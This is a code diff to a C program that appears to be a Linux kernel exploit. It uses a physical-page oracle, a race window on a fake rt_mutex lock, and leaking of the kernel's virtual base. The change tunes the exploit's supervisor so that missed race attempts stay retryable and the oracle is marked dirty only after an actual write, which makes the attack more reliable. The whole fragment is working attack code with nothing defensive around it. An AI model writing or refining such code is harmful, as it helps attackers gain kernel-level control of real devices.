@@ -2241,11 +2241,18 @@ static int slide_restore_physical_oracle(void) {
       slide_trigger_physical_slot(P0_ORACLE_GATE_RESTORE_SLOT);
   int probe_restored =
       slide_trigger_physical_slot(P0_ORACLE_PROBE_RESTORE_SLOT);
+  int restored = gate_restored && probe_restored;
   pr_info("p0 physical restore triggers gate=%d probe=%d "
           "gate_page=%016zx probe_page=%016zx\n",
           gate_restored, probe_restored,
           p0_gate_page_struct, p0_probe_page_struct);
-  return gate_restored && probe_restored;
+  if (restored) {
+    /* Both oracle pages verified restored: the attempt is clean again and
+     * the supervisor may retry with a fresh process/delay instead of
+     * burning the whole run. */
+    app_publish_p0_clean();
+  }
+  return restored;
 }
 
 #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
@@ -2386,13 +2393,20 @@ int app_trigger_fops_slide_route(void) {
           slide_oracle_parent, slide_oracle_target, fake_lock, delay,
           (unsigned int)slide_enter_delay_usec(),
           (unsigned long long)slide_route_fine_delay_ticks);
-  app_publish_writer_started();
+  int triggered;
 #if defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE
   /* Preserve the immediate successful-trigger to CFI handoff. */
-  return slide_trigger_physical_state_report(0);
+  triggered = slide_trigger_physical_state_report(0);
 #else
-  return slide_trigger_physical_state();
+  triggered = slide_trigger_physical_state();
 #endif
+  if (triggered) {
+    /* Only a real write (window=1) makes further attempts unsafe.  A clean
+     * window=0 miss keeps the shared state clean so the supervisor can
+     * retry with the retained p0 offset instead of aborting the run. */
+    app_publish_writer_started();
+  }
+  return triggered;
 }
 #endif
 
@@ -2617,12 +2631,14 @@ static int slide_leak_virtual_base(uintptr_t physical_offset) {
   if (!page_base) {
     goto out;
   }
-  /* Any attempted rt_mutex write makes this supervisor attempt non-retryable. */
-  app_publish_p0_dirty();
   if (!slide_trigger_physical_slot(P0_ORACLE_GATE_SLOT)) {
+    /* window=0: nothing was written, leave the oracle state untouched so a
+     * clean miss stays retryable. */
     pr_error("p0 virtual pipe gate trigger failed\n");
     goto out;
   }
+  /* The gate slot actually wrote; only now is the oracle dirty. */
+  app_publish_p0_dirty();
   gate_result = verify_p0_pipe_oracle_gate();
   if (gate_result != 1) {
     pr_error("p0 virtual pipe reclaim gate=%d\n", gate_result);
